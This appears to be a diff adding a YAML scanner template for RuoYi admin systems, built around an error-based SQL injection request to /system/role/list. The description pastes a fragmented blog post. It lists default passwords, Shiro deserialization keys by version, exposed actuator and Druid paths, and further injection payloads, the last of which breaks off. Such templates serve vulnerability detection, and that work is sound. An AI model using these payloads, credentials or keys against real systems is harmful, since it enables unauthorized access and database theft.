@@ -1,0 +1,262 @@
+Id:
+VulnIde: 'vuln-Tss-1429-2'
+Name: 'ruoyi（若依）漏洞整合'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/system/role/list'
+    PostData: |-
+      pageSize=&pageNum=&orderByColumn=&isAsc=&roleName=&roleKey=&status=&params[beginTime]=&params[endTime]=&params[dataScope]=and extractvalue(1,concat(0x7e,(select database()),0x7e))
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ruoyi（若依）漏洞整合
+
+
+
+
+  原创
+
+
+
+  小白菜安全
+
+
+
+
+
+
+
+  小白菜安全 
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  弱口令
+
+  admin
+  /admin
+
+  admin
+  /admin123
+
+  admin
+  /
+  123456
+
+  ry
+  /
+  123456
+
+  ruoyi
+  /
+  123456
+
+  shiro反序列化漏洞
+
+  ≤4.3.0
+
+  fcq+/xw488hmtcd+cmj3aq==
+
+  >4.3但≤4.5
+
+  zsyk5kp6pzaajlt+eenmlg==
+
+  任意用户注册
+
+  /register
+
+  未授权访问漏洞
+
+  /druid/websession.html
+
+  /system/druid/websession.html
+
+  /actuator/heapdump
+
+  /actuator
+
+  /api/v3/api-docs
+
+  /api/v2/api-docs
+
+  /prod-api/v3/api-docs
+
+  /prod-api/v2/api-docs
+
+  后台SQL注入漏洞
+
+  1.角色管理
+
+  POST
+  /system/role/list HTTP/
+  1
+  .
+  1
+
+  Host
+  :
+
+  Content
+  -Type: application/x-www-form-urlencoded
+
+  Cookie
+  : 
+
+  Connection
+  : close
+
+  pageSize
+  =&pageNum=&orderByColumn=&isAsc=&roleName=&roleKey=&status=¶ms[beginTime]=¶ms[endTime]=¶ms[dataScope]=and extractvalue(
+  1
+  ,concat(
+  0
+  x7e,(select database()),
+  0
+  x7e))
+
+  2.角色编辑
+
+  POST
+  /system/dept/edit HTTP/
+  1
+  .
+  1
+
+  Host
+  : 
+
+  Content
+  -Type: application/x-www-form-urlencoded
+
+  Cookie
+  : 
+
+  DeptName
+  =
+  1
+  &DeptId=
+  100
+  &ParentId=
+  12
+  &Status=
+  0
+  &OrderNum=
+  1
+  &ancestors=
+  0
+  )or(extractvalue(
+  1
+  ,concat((select user()))));#
+
+  3.用户导出
+
+  POST
+  /system/role/export HTTP/
+  1
+  .
+  1
+
+  Host
+  : 
+  127.0.0.1
+
+  Content
+  -Type: application/x-www-form-urlencoded
+
+  Cookie
+  : 
+
+
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-66032）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://127.0.0.1:8003/yaml-payload-for-ruoyi-1.0-SNAPSHOT.jar'
+PocType: yaml
+PocNum: 1
+Hash: ""
